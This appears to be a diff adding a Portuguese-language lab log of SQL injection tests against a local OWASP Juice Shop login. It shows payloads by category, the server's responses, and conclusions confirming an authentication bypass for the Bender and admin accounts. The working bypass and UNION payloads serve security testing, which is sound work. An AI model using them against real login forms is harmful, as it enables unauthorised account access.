@@ -1,0 +1,60 @@
+==============================================================================
+TAREFA 1 - WSTG-INPV-05 (SQL Injection) - Login Bender
+Alvo: http://localhost:3000/rest/user/login  |  conta: bender@juice-sh.op
+==============================================================================
+[info] latencia de referencia (baseline): 0.023s
+
+
+### Categoria 1-boolean-based
+  [!] status=200 t=0.02s | payload="bender@juice-sh.op'--"
+       -> BYPASS->bender@juice-sh.op
+  [!] status=200 t=0.02s | payload="bender@juice-sh.op' OR '1'='1'--"
+       -> BYPASS->admin@juice-sh.op
+  [!] status=200 t=0.03s | payload="' OR 1=1--"
+       -> BYPASS->admin@juice-sh.op
+
+### Categoria 2-error-based
+  [!] status=500 t=0.02s | payload="bender@juice-sh.op'"
+       -> VAZAMENTO-INTERNO HTTP-500
+       resposta: <html>   <head>     <meta charset='utf-8'>      <title>Error</title>     <style>* {   margin: 0;   padding: 0;   outline
+  [ok] status=401 t=0.02s | payload='bender@juice-sh.op"'
+       -> rejeitado-sem-vazamento
+       resposta: Invalid email or password.
+  [ok] status=401 t=0.02s | payload="bender@juice-sh.op' AND 1=CAST('x' AS INTEGER)--"
+       -> rejeitado-sem-vazamento
+       resposta: Invalid email or password.
+
+### Categoria 3-UNION-based
+  [!] status=500 t=0.03s | payload="' UNION SELECT 1--"
+       -> VAZAMENTO-INTERNO HTTP-500
+       resposta: <html>   <head>     <meta charset='utf-8'>      <title>Error</title>     <style>* {   margin: 0;   padding: 0;   outline
+  [!] status=500 t=0.03s | payload="' UNION SELECT 1,2,3,4,5,6,7,8,9--"
+       -> VAZAMENTO-INTERNO HTTP-500
+       resposta: <html>   <head>     <meta charset='utf-8'>      <title>Error</title>     <style>* {   margin: 0;   padding: 0;   outline
+  [!] status=500 t=0.02s | payload="bender@juice-sh.op' UNION SELECT NULL--"
+       -> VAZAMENTO-INTERNO HTTP-500
+       resposta: <html>   <head>     <meta charset='utf-8'>      <title>Error</title>     <style>* {   margin: 0;   padding: 0;   outline
+
+### Categoria 4-time-based-blind
+  [ok] status=401 t=0.29s | payload="bender@juice-sh.op' AND 1=randomblob(100000000)--"
+       -> rejeitado-sem-vazamento
+       resposta: Invalid email or password.
+  [ok] status=401 t=0.02s | payload="naoexiste@test.local' AND 0=randomblob(200000000)--"
+       -> rejeitado-sem-vazamento
+       resposta: Invalid email or password.
+
+==============================================================================
+RESULTADO POR CATEGORIA (WSTG-INPV-05)
+==============================================================================
+  - 1-boolean-based: BYPASS DE AUTENTICACAO confirmado
+  - 2-error-based: vazamento de detalhes internos (sequelize/sqlite)
+  - 3-UNION-based: vazamento de detalhes internos (sequelize/sqlite)
+  - 4-time-based-blind: entrada rejeitada corretamente, sem vazamento
+
+CONCLUSAO:
+  A aplicacao NAO valida corretamente a entrada no campo de login.
+  boolean-based: bypass direcionado a BENDER via truncamento por comentario.
+  error-based  : erros 500 expoem detalhes internos do ORM/BD (sequelize/sqlite).
+  UNION-based  : gera erro (incompatibilidade de colunas) sem autenticar.
+  time-based   : SQLite sem SLEEP(); sem atraso exploravel confiavel.
+  Veredito experimental: VERDADEIRO POSITIVO (SQL Injection presente).
